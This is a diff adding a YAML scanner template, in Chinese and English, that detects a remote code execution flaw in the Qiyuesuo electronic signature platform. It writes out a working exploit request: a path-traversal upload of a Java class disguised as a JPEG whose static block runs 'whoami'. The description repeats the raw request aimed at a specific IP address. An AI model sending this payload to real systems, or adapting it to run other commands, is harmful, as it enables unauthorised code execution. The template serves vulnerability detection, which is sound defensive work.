@@ -1,0 +1,143 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0165
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /callback/%2E%2E;/code/upload
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryco2lQ5vxCOn9Aq2R'
+    PostData: |-
+      ------WebKitFormBoundaryco2lQ5vxCOn9Aq2R
+      Content-Disposition: form-data; name="type";
+
+      TIMETASK
+      ------WebKitFormBoundaryco2lQ5vxCOn9Aq2R
+      Content-Disposition: form-data; name="file";filename="qys.jpg"
+
+      package qiyuesuo;
+
+      import com.qiyuesuo.utask.java.BaseTimerTask;
+
+      public class qiyuesuo004 extends BaseTimerTask {
+          static {try{Runtime.getRuntime().exec("whoami");}catch (Exception e){}}
+      }
+      ------WebKitFormBoundaryco2lQ5vxCOn9Aq2R--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      nt authority
+      desktop-
+      administrator
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 契约锁电子签章系统RCE
+    Description: |-
+      ```
+      POST /callback/%2E%2E;/code/upload HTTP/1.1
+      Host: 103.242.174.137:9180
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/92.0.4515.131 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Accept-Encoding: gzip, deflate
+      Origin: https://103.242.174.137:9180
+      Referer: https://103.242.174.137:9180
+      X-Requested-With: XMLHttpRequest
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryco2lQ5vxCOn9Aq2R
+      Connection: close
+
+      ------WebKitFormBoundaryco2lQ5vxCOn9Aq2R
+      Content-Disposition: form-data; name="type";
+
+      TIMETASK
+      ------WebKitFormBoundaryco2lQ5vxCOn9Aq2R
+      Content-Disposition: form-data; name="file";filename="qys.jpg"
+
+      package qiyuesuo;
+
+      import com.qiyuesuo.utask.java.BaseTimerTask;
+
+      public class qiyuesuo004 extends BaseTimerTask {
+          static {try{Runtime.getRuntime().exec("whoami");}catch (Exception e){}}
+      }
+      ------WebKitFormBoundaryco2lQ5vxCOn9Aq2R--
+      ```
+      响应体出现 `whoami` 输出（Windows 账户名）——命令执行结果回显，是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；无回显的目标应改用反连（oob）类模版。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹：app="契约锁-电子签署平台"
+  en:
+    Name: Qiyuesuo Electronic Signature System RCE
+    Description: |-
+      ```
+      POST /callback/%2E%2E;/code/upload HTTP/1.1
+      Host: 103.242.174.137:9180
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/92.0.4515.131 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Accept-Encoding: gzip, deflate
+      Origin: https://103.242.174.137:9180
+      Referer: https://103.242.174.137:9180
+      X-Requested-With: XMLHttpRequest
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryco2lQ5vxCOn9Aq2R
+      Connection: close
+
+      ------WebKitFormBoundaryco2lQ5vxCOn9Aq2R
+      Content-Disposition: form-data; name="type";
+
+      TIMETASK
+      ------WebKitFormBoundaryco2lQ5vxCOn9Aq2R
+      Content-Disposition: form-data; name="file";filename="qys.jpg"
+
+      package qiyuesuo;
+
+      import com.qiyuesuo.utask.java.BaseTimerTask;
+
+      public class qiyuesuo004 extends BaseTimerTask {
+          static {try{Runtime.getRuntime().exec("whoami");}catch (Exception e){}}
+      }
+      ------WebKitFormBoundaryco2lQ5vxCOn9Aq2R--
+      ```
+      The response body contains the output of `whoami` (a Windows account name) — command execution output echoed back, which is hard evidence.
+      The echoed signature is short; if the page itself contains the same text, a false positive may occur (please manually review the matched evidence); targets without output echo should use an out-of-band (OOB) template instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); call them in argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: app="契约锁-电子签署平台"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
